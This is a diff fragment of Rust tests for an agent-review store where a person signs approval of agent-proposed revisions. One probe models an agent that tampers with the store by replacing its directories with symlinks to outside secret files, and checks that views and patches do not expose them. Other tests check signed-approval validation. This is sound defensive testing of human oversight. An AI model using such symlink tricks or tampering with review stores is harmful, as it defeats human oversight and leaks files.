+            assert_eq!(err.status, 400, "{}: {}", root.display(), err.body);
+        }
+        assert_eq!(store_holds(&env.review, b"OUTSIDE_SECRET_TEXT"), None);
+        store
+            .register_session("p1", &env.root, None, &IrGraph::new())
+            .unwrap();
+    }
+
+    /// Tester probe 786l: the agent can write the review store. `baseline/`, a
+    /// revision's `tree/` or a directory in it replaced by a symlink is not read: no
+    /// view or patch shows what it points to (#782).
+    #[cfg(unix)]
+    #[test]
+    fn store_directories_replaced_by_symlinks_are_not_read() {
+        for which in ["baseline", "revs/rev-1/tree", "revs/rev-1/tree/src"] {
+            let env = Env::new("review-782-store-link");
+            env.write("src/a.c", "int a;\n");
+            let head = env.commit_all();
+            let mut store = env.signed_store();
+            store
+                .register_session("p1", &env.root, Some(&head), &IrGraph::new())
+                .unwrap();
+            env.write("src/a.c", "int a = 1;\n");
+            store
+                .propose(&IrGraph::new(), &[], &args("fix bound"))
+                .unwrap();
+            let outside = env.workspace.join("outside");
+            fs::create_dir_all(outside.join("src")).unwrap();
+            fs::write(outside.join("src/a.c"), "OUTSIDE_SECRET_TEXT\n").unwrap();
+            let dir = env.review.join("projects/p1").join(which);
+            let target = if which.ends_with("src") {
+                outside.join("src")
+            } else {
+                outside.clone()
+            };
+            fs::rename(&dir, dir.with_extension("real")).unwrap();
+            std::os::unix::fs::symlink(&target, &dir).unwrap();
+            for rev in [None, Some(1)] {
+                store.mark_dirty();
+                let query = ViewQuery {
+                    rev,
+                    ..ViewQuery::default()
+                };
+                if let Ok(v) = store.view(&IrGraph::new(), Vec::new(), query) {
+                    let shown = serde_json::to_string(&v).unwrap();
+                    assert!(
+                        !shown.contains("OUTSIDE_SECRET_TEXT"),
+                        "{which} rev={rev:?}"
+                    );
+                }
+            }
+            if let Ok(patch) = store.patch(DiffScope::Cumulative, Some(1)) {
+                assert!(!patch.contains("OUTSIDE_SECRET_TEXT"), "{which}");
+            }
+        }
+    }
+
+    /// Tester perf case (run by hand, release build as shipped: `cargo test --release -p petard-control -- --ignored
+    /// large_repo_timings --nocapture`): 20k files / 500 MB, then a 1 GB ignored core file.
+    #[test]
+    #[ignore]
+    fn large_repo_timings() {
+        let env = Env::new("review-782-perf");
+        env.write(".gitignore", "core.*\n");
+        let chunk = "x".repeat(25_000);
+        for i in 0..20_000 {
+            env.write(
+                &format!("src/d{}/f{i}.c", i % 200),
+                &format!("// {i}\n{chunk}\n"),
+            );
+        }
+        let head = env.commit_all();
+        let mut store = env.signed_store();
+        let started = Instant::now();
+        store
+            .register_session("p1", &env.root, Some(&head), &IrGraph::new())
+            .unwrap();
+        let register = started.elapsed();
+        let source = store
+            .session
+            .as_ref()
+            .unwrap()
+            .state
+            .baseline_source
+            .clone();
+        env.write("src/d0/f0.c", "int changed;\n");
+        let mut timed = |label: &str| {
+            let started = Instant::now();
+            let v = live_view(&mut store);
+            let took = started.elapsed();
+            eprintln!("TIMING {label}: {took:.2?} files={:?}", shown_paths(&v));
+            took
+        };
+        let first = timed("first view");
+        let steady: Vec<Duration> = (0..3).map(|_| timed("view")).collect();
+        let core = Command::new("sh")
+            .arg("-c")
+            .arg("head -c 1000000000 /dev/zero > core.1234")
+            .current_dir(&env.root)
+            .status()
+            .unwrap();
+        assert!(core.success());
+        let with_core: Vec<Duration> = (0..3).map(|_| timed("view + 1 GB core")).collect();
+        eprintln!(
+            "TIMING register={register:.1?} baseline_source={source} first={first:.2?} steady={steady:.2?} with_core={with_core:.2?}"
+        );
+        assert_eq!(source, "git");
+        assert!(steady
+            .iter()
+            .chain(&with_core)
+            .all(|d| *d < Duration::from_secs(1)));
+    }
+
+    /// A file not shown line by line (binary, or over the line budget) shows its size and
+    /// SHA-256; a one-line change in a large file is shown line by line.
+    #[test]
+    fn large_and_binary_files_show_what_they_hold() {
+        let env = Env::new("review-782-large");
+        let big: String = (0..30_000)
+            .map(|i| format!("int v{i} = {i}; /* pad */\n"))
+            .collect();
+        env.write("src/big.c", &big);
+        fs::write(env.root.join("img.bin"), [0u8, 1, 2, 3]).unwrap();
+        let ir = IrGraph::new();
+        let mut store = env.signed_store();
+        store
+            .register_session("p1", &env.root, Some(&env.commit_all()), &ir)
+            .unwrap();
+        assert!(big.len() > diff_engine::MAX_FILE_BYTES);
+        env.write(
+            "src/big.c",
+            &big.replace("int v777 = 777;", "int v777 = 778;"),
+        );
+        fs::write(env.root.join("img.bin"), [0u8, 9, 9]).unwrap();
+        store.mark_dirty();
+        let view = store.view(&ir, Vec::new(), ViewQuery::default()).unwrap();
+        let big_f = view.files.iter().find(|f| f.path == "src/big.c").unwrap();
+        assert!(!big_f.too_large, "a one-line change is shown");
+        assert!(serde_json::to_string(&big_f.hunks)
+            .unwrap()
+            .contains("v777 = 778"));
+        let bin = view.files.iter().find(|f| f.path == "img.bin").unwrap();
+        assert!(bin.is_binary);
+        assert_eq!(bin.size, Some(3));
+        assert_eq!(bin.sha256.as_deref(), Some(sha256_hex(&[0, 9, 9]).as_str()));
+    }
+
+    #[test]
+    fn a_signed_body_without_project_or_fingerprint_is_a_bad_request() {
+        let (_env, mut store) = proposed("review-782-old-body");
+        for body in [r#"{"revision":1}"#, r#"{"revision":1,"project_id":"p1"}"#] {
+            let h = human_sig::sign(
+                &test_keys::human(),
+                "POST",
+                APPROVE_TARGET,
+                body.as_bytes(),
+                human_sig::now_secs(),
+            );
+            let old = human_sig::stored_approval("POST", APPROVE_TARGET, body, |name| {
+                h.pairs()
+                    .iter()
+                    .find(|(n, _)| *n == name)
+                    .map(|(_, v)| v.to_string())
+            });
+            let err = store.approve(1, None, Some(&old)).unwrap_err();
+            assert_eq!(err.status, 400, "{body}: {:?}", err.body);
+        }
+    }
+
+    #[test]
+    fn an_unsigned_legacy_approval_must_be_given_again_with_a_signature() {
+        let (_env, mut store) = proposed("review-782-migrate");
+        // Approved before approvals were signed (no request to keep).
+        store.approve(1, None, None).unwrap();
+        assert_eq!(signed_flag(&mut store, 1), Some(false));
+        assert_eq!(commit_check(&mut store, 1).unwrap_err(), "approval_missing");
+        // Unsigned it stays decided; the person's signed approval replaces it.
+        assert_eq!(
+            reason(&store.approve(1, None, None).unwrap_err()),
+            "not_proposed"
+        );
+        let tree = shown(&mut store, 1);
+        store
+            .approve(1, None, Some(&approval_of("p1", 1, &tree)))
+            .unwrap();
+        assert_eq!(signed_flag(&mut store, 1), Some(true));
+        assert!(commit_check(&mut store, 1).is_ok());
+        // A validly signed revision is not approved twice.
+        let again = store
+            .approve(1, None, Some(&approval_of("p1", 1, &tree)))
+            .unwrap_err();
+        assert_eq!(reason(&again), "not_proposed");
     }
 }
